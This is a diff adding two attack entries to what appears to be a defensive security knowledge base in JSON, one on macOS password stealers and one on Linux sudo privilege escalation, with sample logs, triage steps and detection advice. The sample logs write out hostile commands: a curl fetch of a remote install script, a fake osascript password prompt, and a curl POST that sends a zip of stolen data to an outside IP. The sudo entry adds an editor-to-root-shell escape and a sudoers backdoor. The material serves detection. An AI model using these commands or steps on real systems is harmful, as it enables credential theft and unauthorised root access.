@@ -2181,6 +2181,7 @@
             "log": {
               "at": 2,
               "record": "Sysmon log, event 13",
+              "phrase": "on the server",
               "fields": [
                 {
                   "name": "TargetObject",
@@ -2202,6 +2203,7 @@
             "log": {
               "at": 2,
               "record": "System log, event 7023",
+              "phrase": "on the server",
               "fields": []
             },
             "then": "It says that the Microsoft Defender Antivirus Service stopped with an error. That, just after a restart, is worth a call."
@@ -2214,6 +2216,7 @@
             "log": {
               "at": 2,
               "record": "Sysmon log, event 3",
+              "phrase": "on the server",
               "fields": [
                 {
                   "name": "Image",
@@ -15678,6 +15681,333 @@
       }
     },
     {
+      "id": "attack-mac-password-stealers",
+      "kind": "attack",
+      "section": "attacks",
+      "platforms": [
+        "macos"
+      ],
+      "domains": [
+        "endpoint"
+      ],
+      "title": "Mac password stealers",
+      "aliases": [
+        "Mac infostealer",
+        "macOS infostealer",
+        "fake password window",
+        "ClickFix on a Mac",
+        "osascript",
+        "hidden answer",
+        "dscl authonly"
+      ],
+      "keywords": [
+        "mac password stealers",
+        "credential and identity",
+        "mac infostealer",
+        "macos infostealer",
+        "fake password window",
+        "clickfix on a mac",
+        "osascript",
+        "hidden answer",
+        "dscl authonly",
+        "shub stealer",
+        "macsync",
+        "clicklock",
+        "pamstealer",
+        "crashstealer"
+      ],
+      "categories": [
+        "attacks",
+        "credential-and-identity"
+      ],
+      "summary": "Nobody breaks into the Mac. A window appears that looks like one of Apple's, says that something needs the password, and waits for the owner to type it.",
+      "commonImplementations": [
+        "SHub Stealer",
+        "MacSync",
+        "ClickLock",
+        "PamStealer",
+        "CrashStealer"
+      ],
+      "identifiers": {
+        "ports": [],
+        "filenames": [],
+        "attackIds": [
+          "T1056.002",
+          "T1555.001",
+          "T1204.004"
+        ],
+        "paths": [
+          "sudo eslogger exec",
+          "~/.zsh_history",
+          "~/Library/Keychains/login.keychain-db"
+        ],
+        "implementations": [
+          "SHub Stealer",
+          "MacSync",
+          "ClickLock",
+          "PamStealer",
+          "CrashStealer"
+        ]
+      },
+      "shard": "attacks",
+      "significance": "That one password opens the keychain, where the Mac keeps the others. Saved logins, browser cookies and crypto wallets then leave together in a zip file.",
+      "triage": [
+        "Look for osascript with \"hidden answer\", then dscl with \"-authonly\" soon after. Finding neither does not clear the Mac.",
+        "Ask what was installed that day, and read the shell's history for a line that was pasted.",
+        "Look for new files in ~/Library/LaunchAgents. ClickLock leaves two there, so that it can ask again at the next sign-in."
+      ],
+      "caveats": "macOS asks for your password just after you install something or change a setting. Company tools such as Jamf and Intune also make windows with osascript, so learn which scripts yours runs.",
+      "stop": [
+        "Never paste a line into Terminal because a web page told you to. Get apps from the App Store, or from the maker's own site.",
+        "Keep macOS up to date. Since version 26.4 it can warn about a paste, and it blocks one that leads to an address known to be bad.",
+        "If the password was typed, sign out of everything from another device, then change every password that was saved. A stolen cookie works without one."
+      ],
+      "walk": {
+        "places": [
+          {
+            "name": "Attacker's server",
+            "what": "hands out the script",
+            "icon": "<path d=\"M7 18a5 5 0 0 1-.6-9.96A6 6 0 0 1 18 9a4.5 4.5 0 0 1-.5 9z\"/>"
+          },
+          {
+            "name": "Mac",
+            "what": "runs what it is given",
+            "icon": "<rect x=\"4\" y=\"5\" width=\"16\" height=\"11\" rx=\"1\"/><path d=\"M2 19h20\"/>"
+          },
+          {
+            "name": "Mac's owner",
+            "what": "wanted a free app",
+            "icon": "<circle cx=\"12\" cy=\"8\" r=\"4\"/><path d=\"M4 21c0-4.4 3.6-7 8-7s8 2.6 8 7\"/>"
+          }
+        ],
+        "steps": [
+          {
+            "from": 0,
+            "to": 2,
+            "label": "\"Paste this to install it\"",
+            "text": "A web page offers an app, or asks you to prove that you are human. Either way, it gives you a line to paste into Terminal.",
+            "quiet": "The Mac makes no record of a paste. The page is in the browser's history, and the line is usually in the shell's."
+          },
+          {
+            "from": 2,
+            "to": 1,
+            "label": "Run the line",
+            "text": "It fetches a script and runs it at once. Gatekeeper, which checks apps that you open, never gets to look at it.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, EXEC",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "process.executable.path",
+                  "value": "/bin/zsh"
+                },
+                {
+                  "name": "event.exec.target.executable.path",
+                  "value": "/usr/bin/curl"
+                },
+                {
+                  "name": "event.exec.args",
+                  "value": "curl -fsSL https://files.example/install",
+                  "why": "Where the script came from. Look for other Macs that asked for the same address."
+                }
+              ]
+            }
+          },
+          {
+            "from": 1,
+            "to": 2,
+            "label": "Show a false password window",
+            "text": "It can carry Apple's icon and the owner's real name, and it hides what is typed.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, EXEC",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "process.executable.path",
+                  "value": "/bin/zsh"
+                },
+                {
+                  "name": "event.exec.target.executable.path",
+                  "value": "/usr/bin/osascript",
+                  "why": "The Mac's own tool for running AppleScript."
+                },
+                {
+                  "name": "event.exec.args",
+                  "value": "osascript -e display dialog \"macOS needs your password\" with hidden answer",
+                  "why": "\"hidden answer\" turns the typing into dots."
+                }
+              ]
+            }
+          },
+          {
+            "from": 1,
+            "to": 1,
+            "label": "Try the password",
+            "text": "The script tests it on the Mac itself. If it is wrong, the window comes straight back.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, EXEC",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "process.executable.path",
+                  "value": "/bin/zsh"
+                },
+                {
+                  "name": "event.exec.target.executable.path",
+                  "value": "/usr/bin/dscl"
+                },
+                {
+                  "name": "event.exec.args",
+                  "value": "dscl . -authonly jo",
+                  "why": "This tests a password and does nothing else."
+                }
+              ]
+            },
+            "then": "PamStealer does the test inside its own program, so there is no dscl to find."
+          },
+          {
+            "from": 1,
+            "to": 0,
+            "label": "Send it all away",
+            "text": "The keychain, the browser's passwords and cookies, and any wallets are zipped up and sent.",
+            "log": {
+              "at": 1,
+              "record": "Endpoint Security, EXEC",
+              "phrase": "on the Mac",
+              "fields": [
+                {
+                  "name": "process.executable.path",
+                  "value": "/bin/zsh"
+                },
+                {
+                  "name": "event.exec.target.executable.path",
+                  "value": "/usr/bin/curl"
+                },
+                {
+                  "name": "event.exec.args",
+                  "value": "curl -X POST --data-binary @/tmp/sync_4821/out.zip http://203.0.113.52/",
+                  "why": "A zip file from /tmp, sent to a bare number."
+                }
+              ]
+            }
+          }
+        ]
+      },
+      "locationGuide": {
+        "summary": "",
+        "items": [
+          {
+            "label": "Programs as they start",
+            "value": "sudo eslogger exec",
+            "platform": "macOS",
+            "kind": "command",
+            "note": "Live only. Terminal needs Full Disk Access first."
+          },
+          {
+            "label": "The pasted line",
+            "value": "~/.zsh_history",
+            "platform": "macOS",
+            "kind": "path",
+            "note": "Terminal opens zsh unless you have changed it."
+          },
+          {
+            "label": "What it was after",
+            "value": "~/Library/Keychains/login.keychain-db",
+            "platform": "macOS",
+            "kind": "path",
+            "note": "A copy of this file anywhere else is a bad sign."
+          }
+        ]
+      },
+      "relationships": {
+        "artefacts": [
+          {
+            "id": "artefact-macos-keychain",
+            "title": "macOS Keychain"
+          },
+          {
+            "id": "artefact-browser-password-databases",
+            "title": "Browser password databases"
+          },
+          {
+            "id": "artefact-shell-history",
+            "title": "Shell history"
+          }
+        ],
+        "attacks": [
+          {
+            "id": "attack-launchagent-and-launchdaemon-persistence",
+            "title": "LaunchAgent and LaunchDaemon persistence"
+          }
+        ]
+      },
+      "related": [
+        "artefact-macos-keychain",
+        "artefact-browser-password-databases",
+        "artefact-shell-history",
+        "attack-launchagent-and-launchdaemon-persistence"
+      ],
+      "attack": [
+        {
+          "id": "T1056.002",
+          "name": "Input Capture: GUI Input Capture",
+          "url": "https://attack.mitre.org/techniques/T1056/002/"
+        },
+        {
+          "id": "T1555.001",
+          "name": "Credentials from Password Stores: Keychain",
+          "url": "https://attack.mitre.org/techniques/T1555/001/"
+        },
+        {
+          "id": "T1204.004",
+          "name": "User Execution: Malicious Copy and Paste",
+          "url": "https://attack.mitre.org/techniques/T1204/004/"
+        }
+      ],
+      "sources": [
+        {
+          "label": "Microsoft, fake Mac tools and the stealers behind them",
+          "url": "https://www.microsoft.com/en-us/security/blog/2026/05/06/clickfix-campaign-uses-fake-macos-utilities-lures-deliver-infostealers/"
+        },
+        {
+          "label": "Jamf, PamStealer",
+          "url": "https://www.jamf.com/blog/pamstealer-macos-infostealer-applescript-rust/"
+        },
+        {
+          "label": "The Hacker News, ClickLock",
+          "url": "https://thehackernews.com/2026/07/new-clicklock-macos-stealer-kills-apps.html"
+        },
+        {
+          "label": "Apple, what Terminal does about a paste",
+          "url": "https://support.apple.com/guide/security/terminal-and-script-protections-sece3b202c4b/web"
+        },
+        {
+          "label": "Apple, the eslogger command",
+          "url": "https://keith.github.io/xcode-man-pages/eslogger.1.html"
+        },
+        {
+          "label": "Apple, the dscl command",
+          "url": "https://keith.github.io/xcode-man-pages/dscl.1.html"
+        },
+        {
+          "label": "Elastic, a rule for password windows",
+          "url": "https://github.com/elastic/detection-rules/blob/main/rules/macos/credential_access_promt_for_pwd_via_osascript.toml"
+        },
+        {
+          "label": "MITRE ATT&CK, GUI Input Capture",
+          "url": "https://attack.mitre.org/techniques/T1056/002/"
+        },
+        {
+          "label": "MITRE ATT&CK, Malicious Copy and Paste",
+          "url": "https://attack.mitre.org/techniques/T1204/004/"
+        }
+      ],
+      "lastReviewed": "2026-12-27"
+    },
+    {
       "id": "attack-malicious-documents-and-macros",
       "kind": "attack",
       "section": "attacks",
@@ -20589,6 +20919,7 @@
             "log": {
               "at": 1,
               "record": "Security log, event 4688",
+              "phrase": "on the computer",
               "fields": [
                 {
                   "name": "New Process Name",
@@ -20614,6 +20945,7 @@
             "log": {
               "at": 1,
               "record": "PowerShell log, event 4104",
+              "phrase": "on the computer",
               "fields": [
                 {
                   "name": "ScriptBlockText",
@@ -20632,6 +20964,7 @@
             "log": {
               "at": 1,
               "record": "Sysmon log, event 3",
+              "phrase": "on the computer",
               "fields": [
                 {
                   "name": "Image",
@@ -21848,6 +22181,7 @@
             "log": {
               "at": 2,
               "record": "Sysmon log, event 1",
+              "phrase": "on the laptop",
               "fields": [
                 {
                   "name": "Image",
@@ -22117,9 +22451,7 @@
           "Telephony, then VoIP Calls, in Wireshark",
           "/etc/asterisk/rtp.conf"
         ],
-        "implementations": [
-          "Wireshark"
-        ]
+        "implementations": []
       },
       "locationGuide": {
         "summary": "",
@@ -26447,6 +26779,291 @@
           }
         ]
       }
+    },
+    {
+      "id": "attack-sudo-abuse",
+      "kind": "attack",
+      "section": "attacks",
+      "platforms": [
+        "linux"
+      ],
+      "domains": [
+        "endpoint"
+      ],
+      "title": "Sudo abuse",
+      "aliases": [
+        "sudo privilege escalation",
+        "Linux privilege escalation",
+        "sudoers",
+        "NOPASSWD",
+        "GTFOBins"
+      ],
+      "keywords": [
+        "sudo abuse",
+        "endpoint and persistence",
+        "sudo privilege escalation",
+        "linux privilege escalation",
+        "sudoers",
+        "nopasswd",
+        "gtfobins"
+      ],
+      "categories": [
+        "attacks",
+        "endpoint-and-persistence"
+      ],
+      "summary": "Root is the Linux account that may do anything. A program called sudo lends its power to other accounts, and a file of rules says who may run what. The attacker looks for a rule that gives away more than it was meant to.",
+      "commonImplementations": [],
+      "identifiers": {
+        "ports": [],
+        "filenames": [],
+        "attackIds": [
+          "T1548.003"
+        ],
+        "paths": [
+          "/etc/sudoers and /etc/sudoers.d/",
+          "journalctl -t sudo",
+          "sudo -l -U backup"
+        ],
+        "implementations": []
+      },
+      "shard": "attacks",
+      "significance": "An attacker often starts in a small account that can do very little. One careless rule turns it into root, and root can read every file, switch off the logs and stay for as long as it likes.",
+      "triage": [
+        "Read what sudo wrote about accounts that are not people. \"NOT in sudoers\" and \"command not allowed\" mean that somebody is trying doors.",
+        "Look for a shell with a uid of 0 whose auid belongs to a service.",
+        "Go through each account's rules for NOPASSWD, for ALL, and for editors, file viewers and script languages."
+      ],
+      "caveats": "People who look after servers use sudo all day, and setup tools use it with no password. What stands out is an account that never used it before, or a program that its job does not need.",
+      "stop": [
+        "Name the exact command in every rule, and never an editor or a shell. To let somebody change one file, use sudoedit, which runs the editor as them and not as root.",
+        "Add NOEXEC to a rule. Most programs can then start nothing else.",
+        "Keep sudo up to date. Versions 1.9.14 to 1.9.17 could make anybody root, with no rule at all (CVE-2025-32463)."
+      ],
+      "walk": {
+        "places": [
+          {
+            "name": "Attacker",
+            "what": "is in the backup account",
+            "icon": "<circle cx=\"12\" cy=\"8\" r=\"4\"/><path d=\"M4 21c0-4.4 3.6-7 8-7s8 2.6 8 7\"/>"
+          },
+          {
+            "name": "sudo",
+            "what": "lends out root's power",
+            "icon": "<circle cx=\"8\" cy=\"15\" r=\"4\"/><path d=\"M11 12l9-9M17 6l3 3M14 9l2 2\"/>"
+          },
+          {
+            "name": "Linux server",
+            "what": "does what root says",
+            "icon": "<rect x=\"4\" y=\"3\" width=\"16\" height=\"8\" rx=\"1\"/><rect x=\"4\" y=\"13\" width=\"16\" height=\"8\" rx=\"1\"/><path d=\"M8 7h.01M8 17h.01\"/>"
+          }
+        ],
+        "steps": [
+          {
+            "from": 0,
+            "to": 1,
+            "label": "\"What may I run?\"",
+            "text": "One command lists the rules for the account they are in. If any of those rules needs no password, the question needs none either.",
+            "log": {
+              "at": 2,
+              "record": "systemd journal",
+              "fields": [
+                {
+                  "name": "SYSLOG_IDENTIFIER",
+                  "value": "sudo"
+                },
+                {
+                  "name": "MESSAGE",
+                  "value": "backup : TTY=pts/1 ; PWD=/home/backup ; USER=root ; COMMAND=list",
+                  "why": "\"list\" means that somebody asked. A backup job already knows what it may run."
+                }
+              ]
+            }
+          },
+          {
+            "from": 1,
+            "to": 2,
+            "label": "Run the one allowed program",
+            "text": "The rule lets this account open one settings file as root. The editor it names can also start other programs, and nothing in the rule forbids that.",
+            "log": {
+              "at": 2,
+              "record": "systemd journal",
+              "fields": [
+                {
+                  "name": "SYSLOG_IDENTIFIER",
+                  "value": "sudo"
+                },
+                {
+                  "name": "MESSAGE",
+                  "value": "backup : TTY=pts/1 ; PWD=/home/backup ; USER=root ; COMMAND=/usr/bin/vim /etc/backup.conf",
+                  "why": "It looks like ordinary work, and it is allowed."
+                }
+              ]
+            },
+            "then": "sudo writes down the program it started. What that program starts next is left out, unless \"log_subcmds\" is turned on."
+          },
+          {
+            "from": 0,
+            "to": 2,
+            "label": "Start a shell from the editor",
+            "text": "The editor belongs to root, so the shell does too. Now they can type anything.",
+            "log": {
+              "at": 2,
+              "record": "Audit log, a program started",
+              "fields": [
+                {
+                  "name": "exe",
+                  "value": "/usr/bin/bash"
+                },
+                {
+                  "name": "auid",
+                  "value": "1004",
+                  "why": "The backup account. This number stays the same whoever they turn into."
+                },
+                {
+                  "name": "uid",
+                  "value": "0",
+                  "why": "Root. When it differs from auid, the power was borrowed."
+                },
+                {
+                  "name": "tty",
+                  "value": "pts1",
+                  "why": "A person is typing. A timetable has no terminal."
+                },
+                {
+                  "name": "key",
+                  "value": "rootcmd"
+                }
+              ]
+            },
+            "then": "You only get this with an audit rule for programs that run as root."
+          },
+          {
+            "from": 0,
+            "to": 2,
+            "label": "Give the account everything",
+            "text": "They add a small file of rules. From now on any command works, and no password is asked for.",
+            "log": {
+              "at": 2,
+              "record": "Audit log, a watched file",
+              "fields": [
+                {
+                  "name": "exe",
+                  "value": "/usr/bin/bash",
+                  "why": "An administrator would use visudo, which checks the rules before it saves them."
+                },
+                {
+                  "name": "name",
+                  "value": "/etc/sudoers.d/90-backup"
+                },
+                {
+                  "name": "nametype",
+                  "value": "CREATE"
+                },
+                {
+                  "name": "auid",
+                  "value": "1004"
+                },
+                {
+                  "name": "key",
+                  "value": "sudoers"
+                }
+              ]
+            },
+            "then": "Ask for it with the rule \"-w /etc/sudoers.d -p wa -k sudoers\", and a second one for the main file."
+          }
+        ]
+      },
+      "locationGuide": {
+        "summary": "",
+        "items": [
+          {
+            "label": "The rules",
+            "value": "/etc/sudoers and /etc/sudoers.d/",
+            "platform": "Linux",
+            "kind": "path",
+            "note": "Read every file in the folder, not only the main one."
+          },
+          {
+            "label": "What sudo wrote",
+            "value": "journalctl -t sudo",
+            "platform": "Linux",
+            "kind": "command",
+            "note": "Also in /var/log/auth.log on Debian and Ubuntu, or /var/log/secure on Red Hat."
+          },
+          {
+            "label": "One account's rules",
+            "value": "sudo -l -U backup",
+            "platform": "Linux",
+            "kind": "command",
+            "note": "Run it as root, with the account's name at the end."
+          }
+        ]
+      },
+      "relationships": {
+        "learn": [
+          {
+            "id": "ref-linux-auditd-and-linux-auditing",
+            "title": "auditd and Linux auditing"
+          },
+          {
+            "id": "ref-linux-journalctl-and-linux-logging",
+            "title": "journalctl and Linux logging"
+          }
+        ],
+        "artefacts": [
+          {
+            "id": "artefact-shell-history",
+            "title": "Shell history"
+          }
+        ],
+        "attacks": [
+          {
+            "id": "attack-ssh-authorized-keys-persistence",
+            "title": "SSH authorized_keys persistence"
+          },
+          {
+            "id": "attack-pam-backdoors-and-credential-interception",
+            "title": "PAM backdoors and credential interception"
+          }
+        ]
+      },
+      "related": [
+        "ref-linux-auditd-and-linux-auditing",
+        "ref-linux-journalctl-and-linux-logging",
+        "artefact-shell-history",
+        "attack-ssh-authorized-keys-persistence",
+        "attack-pam-backdoors-and-credential-interception"
+      ],
+      "attack": [
+        {
+          "id": "T1548.003",
+          "name": "Abuse Elevation Control Mechanism: Sudo and Sudo Caching",
+          "url": "https://attack.mitre.org/techniques/T1548/003/"
+        }
+      ],
+      "sources": [
+        {
+          "label": "Sudo, how the rules and the log work",
+          "url": "https://www.sudo.ws/docs/man/sudoers.man/"
+        },
+        {
+          "label": "Sudo, the command itself",
+          "url": "https://www.sudo.ws/docs/man/sudo.man/"
+        },
+        {
+          "label": "Sudo, the hole fixed in 1.9.17p1",
+          "url": "https://www.sudo.ws/security/advisories/chroot_bug/"
+        },
+        {
+          "label": "Linux audit, what each field means",
+          "url": "https://github.com/linux-audit/audit-documentation/blob/main/specs/fields/field-dictionary.csv"
+        },
+        {
+          "label": "MITRE ATT&CK, Sudo and Sudo Caching",
+          "url": "https://attack.mitre.org/techniques/T1548/003/"
+        }
+      ],
+      "lastReviewed": "2026-12-27"
     },
     {
       "id": "attack-supply-chain-compromise",
